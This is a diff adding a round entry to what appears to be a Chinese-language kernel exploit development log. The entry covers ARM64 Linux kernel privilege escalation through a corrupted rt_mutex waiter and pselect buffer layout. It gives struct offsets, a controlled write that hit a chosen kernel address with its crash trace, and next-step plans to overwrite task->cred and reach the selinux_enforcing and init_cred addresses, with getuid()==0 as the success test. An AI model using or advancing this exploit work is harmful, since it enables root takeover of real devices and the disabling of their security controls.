@@ -8461,3 +8461,34 @@ marks：ps-cred=ffffffc1ceb22dc0（g_task） mycred=0
    或者干脆**只用 in 集**（第一集，偏移与 size 无关）：把 waiter 全部关键字段压进 buf+0x78..0x9F，
    即 pc/rb_right/rb_left 都在 in 集里（0x80/0x88/0x90），lock/task/prio 用第二步之外的
    另一条 syscall 补（或把假锁放到 buf+0x88 之后不方便，需重算）。
+
+## A576（round 1222）★★★ 写原语首次命中"我们指定的内核地址"；目标页未映射（syms.txt 的 .kernel2 地址在运行期无效）
+```
+【1】size 自测量（p91，G12_HIJACK3）
+  pselect 会把 res_in 位图写回用户 in 缓冲 ⇒ 变长字节数 = FDS_BYTES(n)。
+  实现：memset(img,0xAA)；pselect(320,img,NULL,NULL,tv=0)；扫第一个 !=0xAA 的位置 ⇒ size。
+  然后按实测 size 构造三集指针 (img, img+size, img+2*size)，把「内核镜像」整块写进 bits：
+     img+0x08 = waiter.pc(写入值) / 0x10 = rb_right=0 / 0x18 = rb_left(写目标)
+     img+0x38 = waiter.task / 0x40 = waiter.lock / 0x48 = waiter.prio
+  这样不再依赖 size 假设（上一轮假设 0x28 是错的：r=161 说明 n≈192 ⇒ size=0x18）。
+
+【2】★★ 首次命中指定内核地址（KP1972，原始）
+  fault = ffffff800ac2dfd0            ← 正是我们设的写目标 &inet6_protos[17]
+  pc    = rb_erase_cached+0x80/0x3f8  ← 那条 `str x10,[x8]` 写指令
+  lr    = rt_mutex_adjust_prio_chain+0x330
+  trace = rb_erase_cached → rt_mutex_adjust_pi → __sched_setscheduler
+  ⇒ 说明：waiter 的 pc/rb_right/rb_left/task/lock/prio **全部按我们的布置生效**，
+     链走到 erase 并把 x8 = 我们指定的目标地址用上了（判据 A 的受控形态完全成立）。
+
+【3】但该页未映射（同 KP 的 abort info）
+  ESR = 0x96000047，WnR = 1（写），pte = 0000000000000000（**页表项为空 = 完全未映射**）
+  ⇒ 0xffffff800ac2dfd0 在运行期根本没有映射。
+  ⇒ 原因：syms.txt 里 .kernel2 段（0xffffff800aa5ab18 + 0x9084f4）的地址在运行期**不成立**；
+     .kernel 段（0xffffff8008080000 + 0x2695260，末端 0xa715260）才是映射的
+     （A568 实测可用的 selinux_enforcing=0xa4e5200、init_cred=0xa4e50d0 都在 .kernel 内 ✓）。
+★ 下一轮（A577）：
+   1) 只在 **.kernel 段范围内**找可写的函数表/指针槽（满足三约束：*(u32*)(t-8)==0、
+      *(u64*)(t+8)==0、(*(u64*)(t+0x10)&~1)==0），或
+   2) 换目标：把 pc 设成"我们喷涂页里的假 cred/假对象地址"、rb_left 设为 task->cred 字段，
+      走"改 cred 指针"路线（副作用写落在我们自己的页里，无害）。
+  判据 B 仍是进程内 getuid()==0。
